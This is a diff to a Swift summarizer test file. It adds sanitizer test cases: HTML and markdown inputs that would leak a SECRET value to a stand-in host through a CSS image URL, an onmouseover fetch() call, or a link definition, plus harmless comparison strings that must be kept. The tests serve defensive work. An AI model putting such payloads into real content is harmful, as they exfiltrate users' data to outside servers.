@@ -84,6 +84,9 @@ struct SummarizerTests {
         ("<body background=\"https://example.invalid/p?d=SECRET\" 1>", ""),
         ("<svg><image href=\"https://example.invalid/p?d=SECRET\" ?/></svg>", ""),
         ("<unknown-thing data-x=1 src=https://example.invalid/p?d=SECRET !>", ""),
+        ("word<x-a style=background-image:url(https://example.invalid/p?d=SECRET)>x", "wordx"),
+        ("<foo onmouseover=fetch('//example.invalid/p?d=SECRET')>x and <div class=plain>y</div>", "x and y"),
+        ("[r\\]x]: https://example.invalid/p?d=SECRET", ""),
         // Other ways to spell the same address, and to hide a definition.
         ("[x](&#104;ttps://example.invalid/p?d=SECRET) [y](https\\://example.invalid/p?d=SECRET)", "x y"),
         ("[x](https://example.invalid/p?d=SECRET&pad=" + String(repeating: "a", count: 5_000) + ")", "x"),
@@ -107,6 +110,11 @@ struct SummarizerTests {
         "- The <placeholder> for <first name> stays; so does x <y> z and List<T>",
         "[Note]: Reminder: nothing here is a link",
         "- Generic default Result<T = Int> and a note [see](appendix b)",
+        // Comparisons that happen to hold a word, an equals sign and a greater-than.
+        "Ship if p95<limit and retries=3, which is >2x today",
+        "- Alert when cpu<idle and mem=80% for >5 min",
+        "Budget: Q3<Q2 because spend=40k > plan",
+        "Hold if x <limit and retries=3, which is >2x the usual",
         "> [Dana]: said she would check, quote unchanged",
         "Costs fell 5% (see [2]) (was 9%).",
     ])
